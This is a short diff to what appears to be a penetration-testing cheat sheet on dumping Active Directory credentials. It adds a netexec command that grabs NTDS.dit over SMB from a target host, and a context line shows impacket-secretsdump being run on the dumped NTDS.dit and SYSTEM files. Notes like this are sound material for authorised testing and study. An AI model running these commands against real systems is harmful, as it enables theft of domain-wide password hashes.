@@ -87,5 +87,6 @@ impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
 
 #### Using `Netexec` to capture `NTDS.dit`
 ```bsah
-
+netexec smb <TARGET IP> -u <USERNAME> -p <PASSWORD> -M ntdsutil
 ```
+
